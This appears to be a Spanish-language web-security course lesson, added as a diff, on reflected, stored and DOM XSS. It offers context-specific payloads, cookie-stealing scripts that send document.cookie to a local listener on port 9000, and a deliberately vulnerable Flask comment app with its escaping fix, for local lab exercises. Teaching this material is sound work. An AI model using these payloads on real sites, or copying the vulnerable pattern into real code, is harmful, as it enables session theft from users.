@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>XSS: reflejado, almacenado y DOM - Curso Completo de Seguridad Web</title>
+<link rel="stylesheet" href="../../../../assets/css/style.css">
+</head>
+<body class="lesson-page">
+<header class="lesson-topbar">
+  <span class="course-name">Curso Completo de Seguridad Web</span>
+  <span class="lesson-tag">Módulo 3 · XSS y CSRF</span>
+</header>
+<main class="lesson-content">
+<h1>XSS: reflejado, almacenado y DOM</h1>
+<p class="lead">El XSS (Cross-Site Scripting) es la inyección del lado del navegador: el atacante logra que el sitio ejecute JavaScript que él escribió, en el navegador de una víctima. Hay tres sabores —reflejado, almacenado y DOM— y la diferencia no es del payload sino del viaje que hace: cuándo entra, dónde se guarda y cómo termina en el HTML.</p>
+
+<blockquote>
+El XSS no ataca al servidor: ataca a los usuarios del sitio. El código inyectado corre con el origen del sitio, así que puede leer cookies de sesión, modificar la página que la víctima ve, secuestrar formularios y, con tokens, hacer acciones en nombre del usuario. El payload clásico <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> es solo la prueba de que el canal existe; el daño real va mucho más allá.
+</blockquote>
+
+<h2>Los tres tipos de XSS</h2>
+<p>La clasificación más usada separa el XSS por cómo viaja el payload:</p>
+<table>
+<thead>
+<tr><th>Tipo</th><th>Cómo entra</th><th>Dónde se ejecuta</th><th>Permanencia</th></tr>
+</thead>
+<tbody>
+<tr><td>Reflejado</td><td>En la URL o un parámetro</td><td>En la respuesta de esa misma petición</td><td>Se va al recargar</td></tr>
+<tr><td>Almacenado</td><td>En un formulario (comentario, perfil)</td><td>En la página donde se muestra a todos</td><td>Persiste en la base de datos</td></tr>
+<tr><td>DOM</td><td>En el propio JavaScript de la página</td><td>En el navegador, sin pasar por el servidor</td><td>Depende de la página</td></tr>
+</tbody>
+</table>
+
+<h3>Reflejado: el payload que vuelve en la respuesta</h3>
+<p>El servidor toma un parámetro de la URL y lo imprime en la respuesta sin escapar. El clásico es un buscador que repite el término buscado:</p>
+<pre><code>&lt;?php
+$q = $_GET["q"];
+echo "Resultados para: " . $q . "&lt;br&gt;";</code></pre>
+<p>La víctima tiene que visitar la URL envenenada (el atacante la manda por correo o la esconde en un enlace). El payload:</p>
+<pre><code>http://127.0.0.1:8080/buscar.php?q=&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code></pre>
+<p>El payload viaja en la URL, el servidor lo refleja en el HTML y el navegador lo ejecuta. La clave es que el atacante necesita que la víctima haga clic; por eso el reflejado se llama "one-click".</p>
+
+<h3>Almacenado: el payload que se guarda y se propaga</h3>
+<p>El input del atacante se guarda en la base de datos (un comentario, un nombre de usuario, un mensaje) y se muestra después a cada visitante. No hay clic de por medio: el atacante inyecta una vez y todos los que vean la página quedan comprometidos. Es el más peligroso de los tres:</p>
+<pre><code>&lt;textarea&gt;&lt;/textarea&gt;&lt;script&gt;fetch("http://127.0.0.1:9000/robar?c=" + document.cookie)&lt;/script&gt;</code></pre>
+<p>En un foro o panel de comentarios, ese payload se ejecuta en el navegador de cualquiera que abra la página. Los atacantes usan el almacenado para montar keyloggers de navegador, redirigir a phishing o robar sesiones en masa.</p>
+
+<h3>DOM: el payload que nunca toca el servidor</h3>
+<p>Acá el problema vive 100% en el JavaScript del cliente. La página toma un valor del hash o de un parámetro y lo escribe en el DOM con <code>innerHTML</code> sin sanear. El payload no se refleja en el HTML del servidor: solo lo manipula el navegador:</p>
+<pre><code>&lt;script&gt;
+  const nombre = location.hash.split("#")[1];
+  document.getElementById("saludo").innerHTML = "Hola, " + nombre;
+&lt;/script&gt;</code></pre>
+<p>Un <code>innerHTML</code> con input es el error más común de XSS DOM. El payload va en el hash, así que ni siquiera llega al servidor:</p>
+<pre><code>http://127.0.0.1:8080/index.html#&lt;img src=x onerror=alert(1)&gt;</code></pre>
+<p>El navegador arma el saludo y, al parsear <code>innerHTML</code>, el <code>img</code> con <code>onerror</code> ejecuta el alert. Los frameworks modernos (React, Vue, Angular) escapan por defecto, pero <code>dangerouslySetInnerHTML</code> y el <code>v-html</code> reabren la puerta.</p>
+
+<div class="callout warn">
+<strong class="tag">Cuidado</strong>
+Un payload puede tener varias formas, y el clásico <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> no siempre funciona: en un atributo HTML, <code>&lt;script&gt;</code> no se ejecuta y hay que usar otro vector, como <code>&lt;img src=x onerror=alert(1)&gt;</code> o <code>javascript:alert(1)</code> en un href. El payload depende del contexto donde termina: dentro de un tag, dentro de un atributo, dentro de un string de JS o dentro de una URL.</div>
+
+<h2>Cómo se explota cada tipo</h2>
+<p>Los tres tipos se combinan en la práctica. El flujo de un ataque real de sesión robada:</p>
+<table>
+<thead>
+<tr><th>Paso</th><th>Tipo usado</th><th>Acción</th></tr>
+</thead>
+<tbody>
+<tr><td>1</td><td>Reflejado o almacenado</td><td>Inyectar el payload que roba la cookie</td></tr>
+<tr><td>2</td><td>Cualquiera</td><td>La cookie viaja al servidor del atacante</td></tr>
+<tr><td>3</td><td>—</td><td>El atacante la usa para entrar a la sesión</td></tr>
+<tr><td>4</td><td>—</td><td>Ejecutar acciones como el usuario legítimo</td></tr>
+</tbody>
+</table>
+
+<h3>Dónde buscar XSS en una auditoría</h3>
+<ul>
+<li><strong>Reflejado</strong>: todo parámetro que se imprime en la respuesta, sobre todo buscadores, filtros, mensajes de error y ordenamiento.</li>
+<li><strong>Almacenado</strong>: formularios que guardan texto visible a otros: comentarios, reseñas, perfiles, títulos, salas de chat.</li>
+<li><strong>DOM</strong>: <code>innerHTML</code>, <code>outerHTML</code>, <code>document.write</code>, <code>location.hash</code>, <code>postMessage</code> y cualquier fuente que alimente un sink.</li>
+</ul>
+
+<h2>Payloads por contexto: adaptar el vector al lugar</h2>
+<p>Un mismo input termina en lugares distintos del HTML según cómo se imprima, y cada lugar necesita un payload distinto. Por eso la prueba se hace por contexto, no con un único payload mágico:</p>
+<table>
+<thead>
+<tr><th>Contexto</th><th>Cómo se ve en el código</th><th>Payload clásico</th></tr>
+</thead>
+<tbody>
+<tr><td>Texto HTML</td><td><code>&lt;p&gt;{{ input }}&lt;/p&gt;</code></td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td></tr>
+<tr><td>Atributo HTML</td><td><code>&lt;img src="{{ input }}"&gt;</code></td><td><code>" onerror="alert(1)</code></td></tr>
+<tr><td>String JS</td><td><code>var x = "{{ input }}"</code></td><td><code>"; alert(1); //</code></td></tr>
+<tr><td>Atributo URL</td><td><code>&lt;a href="{{ input }}"&gt;</code></td><td><code>javascript:alert(1)</code></td></tr>
+</tbody>
+</table>
+
+<h3>Por qué <code>&lt;script&gt;</code> no siempre funciona</h3>
+<p>Un <code>&lt;script&gt;</code> inyectado dentro de un tag (por ejemplo <code>&lt;img &lt;script&gt;...&gt;</code>) no se ejecuta porque el parser ya está adentro de un tag. Ahí se usan atributos con manejadores de eventos como <code>onerror</code>, <code>onload</code> u <code>onfocus</code>, que el navegador ejecuta cuando ocurre el evento. La regla: el vector se elige según dónde termina el input, no según lo que el atacante prefiera.</p>
+
+<h3>Los payloads de alert(1) son solo la prueba</h3>
+<p>El <code>alert(1)</code> demuestra que hay XSS, pero no es el ataque. El ataque real roba cookies, captura teclas, secuestra la sesión o redirige a un sitio de phishing. En un laboratorio se prueba con alert para confirmar el canal; en un informe se reporta el impacto real posible, no el popup.</p>
+
+<div class="callout danger">
+<strong class="tag">Alerta</strong>
+El anti-patrón es escapar en el lugar equivocado o escapar dos veces. Escapar en el backend con HTML-encoding y volver a imprimir el texto ya escapado dentro de un atributo JS produce doble escape que rompe el contenido y a veces reintroduce la inyección. La corrección es escapar según el contexto exacto (HTML, atributo, JS, URL) con las funciones dedicadas de la librería (como <code>escapeHtml</code> o el escapado automático de plantillas), una sola vez, en el punto de salida. Y sobre todo: preferir no escribir HTML con input, y cuando no haya opción, sanitizar con una librería probada.</div>
+
+<h2>Ejemplo completo: de payload a cookie robada</h2>
+<p>Montá en un laboratorio local un mini sitio vulnerable en Flask que guarda comentarios y los muestra sin escapar. El servidor vulnerable:</p>
+<pre><code>from flask import Flask, request
+from markupsafe import escape
+
+app = Flask(__name__)
+comentarios = []
+
+@app.route("/", methods=["GET", "POST"])
+def index():
+    if request.method == "POST":
+        comentarios.append(request.form["texto"])
+    lista = "".join("&lt;div&gt;" + c + "&lt;/div&gt;" for c in comentarios)
+    return "&lt;h1&gt;Comentarios&lt;/h1&gt;" + lista</code></pre>
+<p>El atacante postea un comentario con el payload de robo de cookies:</p>
+<pre><code>&lt;script&gt;new Image().src="http://127.0.0.1:9000/c?" + document.cookie&lt;/script&gt;</code></pre>
+<p>Todo visitante que abra la página ejecuta el script y su cookie viaja al listener del atacante en el puerto 9000. La corrección mínima es escapar en la salida con <code>escape()</code> de markupsafe (que Flask ya incluye):</p>
+<pre><code>from markupsafe import escape
+
+@app.route("/", methods=["GET", "POST"])
+def index():
+    if request.method == "POST":
+        comentarios.append(escape(request.form["texto"]))
+    lista = "".join("&lt;div&gt;" + c + "&lt;/div&gt;" for c in comentarios)
+    return "&lt;h1&gt;Comentarios&lt;/h1&gt;" + lista</code></pre>
+<p>El payload ahora se ve como texto plano (<code>&lt;script&gt;</code> se convierte en <code>&amp;lt;script&amp;gt;</code>) y nunca se ejecuta. En el trabajo real esto se combina con Content Security Policy, que es la siguiente lección.</p>
+
+<h2>Cómo se hace en un trabajo real</h2>
+<ul>
+<li><strong>En el desarrollo</strong>: el framework escapa por defecto; la regla es no usar <code>innerHTML</code> ni <code>dangerouslySetInnerHTML</code> sin una revisión de seguridad del dato.</li>
+<li><strong>En la auditoría</strong>: se prueban los tres tipos por separado, con payloads específicos por contexto (tag, atributo, JS, URL) y se registra el flujo completo entrada-salida.</li>
+<li><strong>Con herramientas</strong>: ZAP y Burp tienen scanners de XSS, pero el hallazgo manual en DOM y en flujos de varios pasos se les escapa; se combina scanner con prueba manual.</li>
+<li><strong>En la corrección</strong>: escapar en salida, sanitizar el HTML rico solo con librerías probadas, marcar cookies como HttpOnly y desplegar una CSP estricta.</li>
+<li><strong>En la clasificación</strong>: el XSS se reporta con su tipo exacto y el contexto del payload: un reflejado en un atributo y un almacenado en el perfil se corrigen distinto y tienen prioridades distintas.</li>
+</ul>
+
+<h2>Mini ejercicio</h2>
+<ol>
+<li>Levantá DVWA y entrá a la sección XSS Reflected en <code>http://127.0.0.1:8080</code>.</li>
+<li>En el campo, probá el payload <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> y confirmá que se ejecuta.</li>
+<li>Repetí con <code>&lt;img src=x onerror=alert(1)&gt;</code> y explicá por qué funciona si la página ya tenía un input.</li>
+<li>Andá a la sección XSS Stored, posteá un mensaje con <code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code> y recargá la página desde otra pestaña para ver que se ejecuta sin hacer clic.</li>
+<li>En Juice Shop, buscá el XSS almacenado en los comentarios de productos y anotá en qué elemento HTML se refleja tu texto.</li>
+</ol>
+<p>Si completaste los 5 pasos, ya sabés distinguir reflejado de almacenado y probar payloads por contexto.</p>
+<p class="lesson-end">Siguiente lección: cómo se mitiga el XSS, con escaping contextual y Content Security Policy.</p>
+</main>
+<footer class="lesson-nav">
+  <a id="prevLesson" class="nav-link prev">← Anterior</a>
+  <button id="markDone" class="btn-done">Marcar como completada</button>
+  <a id="nextLesson" class="nav-link next">Siguiente →</a>
+</footer>
+<script src="../../../../assets/js/lesson.js"></script>
+</body>
+</html>
